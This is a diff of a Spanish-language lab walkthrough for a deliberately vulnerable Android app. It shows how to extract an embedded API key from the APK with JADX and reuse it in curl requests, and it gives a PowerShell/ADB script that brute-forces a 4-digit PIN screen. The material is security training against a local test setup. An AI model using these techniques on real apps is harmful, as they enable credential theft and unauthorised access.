@@ -20,26 +20,55 @@ sudo docker compose up --build
 - Antes de cada caso registrar versión y SHA del APK, commit del backend, usuario y estado de los datos.
 - Restaurar la base o los datos locales cuando una prueba altere condiciones necesarias para otro reto.
 
-## M1 — Improper Credential Usage: credencial de servicio en APK
+## M1 — Improper Credential Usage: API key de servicio embebida en APK
 
-**Estado:** validador backend implementado. Extracción desde APK **pendiente**.
+**Estado:** credencial y llamada Android implementadas en el código fuente; validador FastAPI y pruebas de contrato presentes. **No consta una extracción de la clave desde APK ni una explotación end-to-end observada durante esta conversación.**
 
-**Función legítima:** SIMA Store consulta el servicio ficticio de validación de licencias.
+### Diseño y función legítima
 
-**Defecto previsto:** el APK incluye una credencial de servicio compartida `SIMA_LICENSE_VALIDATOR_KEY`.
+1. El usuario entra en **Library → View Key**, supera el PIN local y llega a `ActivationKeyActivity`.
+2. Al pulsar **Validate License**, `ApiClient.validateLicense()` envía `game_id` y `license_key` a `POST /license-validator/api/licenses/validate`.
+3. El cliente coloca `X-API-Key: SIMA_LICENSE_VALIDATOR_KEY` **sin JWT**. El secreto está incorporado en `android/app/src/main/java/com/simastore/security/LabServiceCredential.java`.
+4. El backend valida la credencial del servicio, luego busca la combinación licencia/juego en SQLite y devuelve `valid`. La acción no genera ni revela licencias desconocidas.
 
-**Prueba reproducible del backend (no demuestra todavía extracción del APK):**
+### Preparación y prueba del backend (Kali Linux)
+
+Levantar el backend: `sudo docker compose up --build` desde el directorio del repositorio. Puerto `8100`; Swagger único `http://localhost:8100/api/docs`.
 
 ```bash
-curl -i -X POST http://localhost:8100/license-validator/api/licenses/validate \
-  -H 'Content-Type: application/json' \
+URL='http://localhost:8100/license-validator/api/licenses/validate'
+BODY='{"game_id":1001,"license_key":"SIMA-00000065-00001389-000003E9"}'
+
+# Control positivo previsto: HTTP 200, valid=true (con datos demo intactos).
+curl -i -X POST "$URL" -H 'Content-Type: application/json' \
+  -H 'X-API-Key: SIMA_LICENSE_VALIDATOR_KEY' -d "$BODY"
+
+# Control negativo 1: HTTP 401 sin API key.
+curl -i -X POST "$URL" -H 'Content-Type: application/json' -d "$BODY"
+
+# Control negativo 2: HTTP 403 con API key errónea.
+curl -i -X POST "$URL" -H 'Content-Type: application/json' \
+  -H 'X-API-Key: INVALID_KEY' -d "$BODY"
+
+# Control de licencia inválida: HTTP 200, valid=false.
+curl -i -X POST "$URL" -H 'Content-Type: application/json' \
   -H 'X-API-Key: SIMA_LICENSE_VALIDATOR_KEY' \
-  -d '{"game_id":1001,"license_key":"SIMA-00000065-00001389-000003E9"}'
+  -d '{"game_id":1001,"license_key":"INVALID_LICENSE"}'
 ```
 
-Resultado esperado según contrato: HTTP 200 con `valid:true`, juego 1001 y título correspondiente. Realizar controles idénticos sin `X-API-Key` (401) y con una clave errónea (403).
+El ejemplo positivo presupone la base demo original. Ante base alterada, usar una combinación real extraída legítimamente de la biblioteca de Alice.
 
-**Para completar M1:** generar APK con integración real, localizar la constante con JADX, demostrar que la credencial obtenida del APK es idéntica a la aceptada por el validador y repetir la petición. **No considerar validada la explotación solo porque la clave aparezca publicada en el README.**
+### Ingeniería inversa y comprobación M1
+
+1. Compilar u obtener el APK del laboratorio Android sin cambiar código. Se puede usar `adb shell pm path com.simastore` y `adb pull` sobre la ruta informada si el APK ya está instalado.
+2. Abrir el APK en **JADX GUI**; buscar `LabServiceCredential` y el valor de `LICENSE_VALIDATOR_API_KEY`. Como prueba complementaria, buscar el literal en DEX (`unzip -p app-debug.apk 'classes*.dex' | strings | grep -F 'SIMA_LICENSE_VALIDATOR_KEY'`), sabiendo que `strings` no garantiza encontrar todas las representaciones.
+3. **Usar el valor realmente obtenido del APK**, no copiarlo del README, para repetir la solicitud HTTP desde Kali **sin token JWT**.
+4. Documentar captura del APK/JADX, request y respuesta con API key, controles HTTP 401/403, hash SHA-256 del APK, fecha y versión del backend.
+5. Desde Android comprobar la función normal **Library → View Key → PIN → Validate License** y que un fallo de red no borre la licencia previamente sincronizada.
+
+**Criterio de éxito:** clave extraída del APK se reutiliza fuera de Android y obtiene respuesta autorizada del servicio; se observa rechazo sin esa clave. **La implementación está confirmada por inspección de código; el éxito de explotación M1 no se ha afirmado.** El servicio no entrega claves ajenas, solo verifica las suministradas.
+
+**Fuente:** `app/license_validator.py`, `android/app/src/main/java/com/simastore/data/api/ApiClient.java` y `android/docs/M1_LICENSE_VALIDATOR_ANDROID.md`.
 
 ## M2 — Inadequate Supply Chain Security: jsoup vulnerable
 
@@ -52,33 +81,59 @@ Resultado esperado según contrato: HTTP 200 con `valid:true`, juego 1001 y tít
 
 **Control negativo:** compilar con versión corregida y confirmar desaparición de la dependencia vulnerable. **No afirmar XSS ni ejecución de código sin un flujo de datos alcanzable y demostración de impacto.**
 
-## M3 — Insecure Authentication/Authorization: fuerza bruta de PIN
+## M3 — Insecure Authentication/Authorization: fuerza bruta del PIN desde ADB
 
-**Estado: VALIDADO FUNCIONALMENTE EN EMULADOR (prueba manual asistida por ADB, informada por el usuario el 4 de diciembre de 2026).**
+**Estado: VALIDADO FUNCIONALMENTE EN EMULADOR, con evidencia aportada por el usuario el 4 de diciembre de 2026.** Se encontraron `1234` y se abrió la pantalla de activación. La sesión de prueba ejecutó **35 intentos**, del `1200` al `1234`, no un barrido completo de 10 000. Este tramo acotado sirvió para confirmar técnicamente el ataque, pero **no es el script general correcto para el walkthrough**.
 
-**Objetivo:** probar PIN de 4 cifras sin limitación de intentos desde la interfaz, sin leer `sima_local.db`, sin parchear `verifyPin()` y sin explotar M4.
+### Causa raíz y alcance
 
-**Implementación inspeccionada:** `android/app/src/main/java/com/simastore/ui/PinActivity.java`, `data/local/PinRepository.java` y `PinHasher.java`. PIN local SHA-256 sin salt; el verificador no implementa contador, retraso, bloqueo ni rate limiting. `PinActivity` limpia el campo después de cada PIN incorrecto.
+El PIN consta de cuatro cifras (10 000 combinaciones posibles). `PinActivity` envía la entrada a `PinRepository.verifyPin()`, que compara SHA-256 del candidato con `pin_security.pin_hash` sin contador, bloqueo ni espera progresiva. La vista limpia el PIN después de cada error. **No** se necesita modificar el APK, recuperar un hash, usar SQLite directamente ni explotar M4.
 
-**Condiciones reales de la prueba:** emulador Android controlado por ADB desde PowerShell de Windows, SIMA Store instalada y sesión legítima abierta, pantalla `PinActivity` en modo `VERIFY`, PIN de prueba conocido `1234`.
+### Preparación normal
 
-**Descubrimiento del control:** se ejecutó `uiautomator dump /sdcard/window.xml` y se leyó `window.xml`. El elemento `com.simastore:id/btnPinSubmit` tenía `bounds="[53,1025][1027,1151]"`, cuyo centro es `(540,1088)`. Estas coordenadas pertenecen **solo al dispositivo y estado de interfaz ensayados**; no son universales.
+1. Instalar la app original y abrir sesión demo en el emulador Android.
+2. En **Library → View Key**, configurar un PIN si es la primera vez (modo SETUP); volver a la biblioteca y abrir **View Key** de nuevo (modo VERIFY).
+3. En Windows PowerShell, ubicarse en `C:\Users\FERNANDO\AppData\Local\Android\Sdk\platform-tools` y comprobar la conexión con `.\adb.exe devices -l`.
+4. Confirmar el envío del PIN `.\adb.exe shell input text 0000`. No confiar en `keyevent 66` para este formulario: durante la prueba no accionó el botón **Continue**.
 
-**Prueba de un intento desde PowerShell:**
+### Descubrir el botón por ID sin modificar el APK
 
 ```powershell
-.\adb.exe shell input text 1200
+.\adb.exe shell uiautomator dump /sdcard/window.xml
+.\adb.exe shell cat /sdcard/window.xml > window.xml
+
+[xml]$ui = Get-Content .\window.xml -Raw
+$boton = $ui.SelectSingleNode(
+    '//*[@resource-id="com.simastore:id/btnPinSubmit"]'
+)
+if ($null -eq $boton) { throw "No se encontró btnPinSubmit" }
+
+$bounds = $boton.GetAttribute("bounds")
+if ($bounds -notmatch '\[(\d+),(\d+)\]\[(\d+),(\d+)\]') {
+    throw "Bounds no reconocidos: $bounds"
+}
+$x = [int](([int]$Matches[1] + [int]$Matches[3]) / 2)
+$y = [int](([int]$Matches[2] + [int]$Matches[4]) / 2)
+Write-Host "Botón: $bounds; centro X=$x Y=$y"
+```
+
+**Resultado real del dispositivo probado:** `bounds=[53,1025][1027,1151]`, centro **X=540, Y=1088**. Volver a identificar si cambia orientación, escala o disposición. Para pulsar manualmente:
+
+```powershell
+.\adb.exe shell input text 0000
 .\adb.exe shell input tap 540 1088
 ```
 
-**Bucle utilizado (se inicia con `$adb=".\adb.exe"; $x=540; $y=1088`):**
+### Script general correcto: fuerza bruta 0000–9999, sin sesgo hacia un PIN conocido
+
+La versión reutilizable está guardada en **[`scripts/m3-bruteforce.ps1`](scripts/m3-bruteforce.ps1)**. Se ejecuta desde PowerShell en `platform-tools`. Tiene una espera breve y se detiene al detectar que salió de `PinActivity`:
 
 ```powershell
 $adb = ".\adb.exe"
 $x = 540
 $y = 1088
 
-for ($i = 1200; $i -le 1300; $i++) {
+for ($i = 0; $i -le 9999; $i++) {
     $pin = "{0:D4}" -f $i
     Write-Host "Probando PIN: $pin"
 
@@ -96,11 +151,16 @@ for ($i = 1200; $i -le 1300; $i++) {
 }
 ```
 
-**Resultado observado:** la salida compartida muestra intentos `1200` a `1234`, inclusive (**35 intentos**), seguidos de `Posible PIN encontrado: 1234`. El usuario **confirmó explícitamente que se abrió la pantalla de activación** al acertar. Este segundo dato permite descartar que el único indicio haya sido una salida de Activity por cierre inesperado.
+**Importante:** el script completo se ofrece como procedimiento general; el experimento confirmado por el usuario utilizó un rango acotado. La detección de salida de Activity **no prueba por sí misma** éxito: verificar visualmente que se abrió `ActivationKeyActivity` y la licencia. Un cierre inesperado puede producir una transición semejante.
 
-**Alcance y límites:** validado el ataque de fuerza bruta en un tramo acotado y el acceso posterior al recurso protegido. **No se ha ejecutado ni documentado un barrido completo 0000–9999**, ni pruebas formales adicionales de cero inicial, reinicio o separación Alice/Bob. El script detecta transición de Activity; por sí solo no distingue éxito de crash, por lo que requiere comprobación visual.
+### Evidencia histórica realmente observada
 
-**Pruebas complementarias recomendadas:** repetir desde una instalación limpia, probar PIN `0042` para preservar ceros iniciales, confirmar que un PIN incorrecto no concede acceso y verificar aislamiento entre usuarios. Conservar vídeo/captura y SHA del APK para trazabilidad.
+- PowerShell envió PINs `1200`, `1201`, …, `1234`, pulsando `btnPinSubmit` mediante el centro calculado del control.
+- La salida compartida terminó con `Posible PIN encontrado: 1234`.
+- El usuario confirmó que **se abrió la pantalla de activación del juego**. Son **35 intentos** y una verificación positiva del acceso, suficientes para confirmar funcionalmente la fuerza bruta sin límite en ese tramo.
+- Para documentación de rigor adicional: conservar captura/vídeo y hash del APK; probar `0042` (ceros iniciales), aislamiento Alice/Bob, persistencia tras reinicio y un barrido más amplio. **No se afirma haber realizado esos controles.**
+
+**Fuente:** `android/app/src/main/java/com/simastore/ui/PinActivity.java`, `android/app/src/main/java/com/simastore/data/local/PinRepository.java` y `PinHasher.java`.
 
 ## M4 — Insufficient Input/Output Validation: SQL Injection local
 
@@ -198,9 +258,9 @@ No atribuir SQLi local al buscador `GET /api/games?q=`, que consulta el backend.
 
 | Caso | Estado verificable al crear esta guía | Evidencia que falta |
 |---|---|---|
-| M1 | Backend implementado | APK, extracción real y petición con clave extraída |
+| M1 | Android y backend implementados en fuente; explotación no acreditada | APK, extracción real, petición con clave extraída y controles 401/403 |
 | M2 | Experimento separado documentado | Presencia en APK principal y, si se reclama, exploit real |
-| M3 | **Validado funcionalmente en emulador (4-dic-2026): 35 intentos, PIN 1234 y pantalla de activación abierta** | Captura/registro de APK, barrido completo y controles adicionales opcionales |
+| M3 | **Validado funcionalmente en emulador (4-dic-2026): 35 intentos 1200–1234 y pantalla de activación abierta** | Script general 0000–9999 publicado; no se afirma su ejecución completa. Captura/registro de APK y controles adicionales opcionales |
 | M4 | Bloqueado por diseño | Entrada SQL local explotable, salida y control |
 | M5 | Diseño acordado | HTTPS + comparación con/sin pinning |
 | M6 | Diseño acordado | Logcat de APK real |
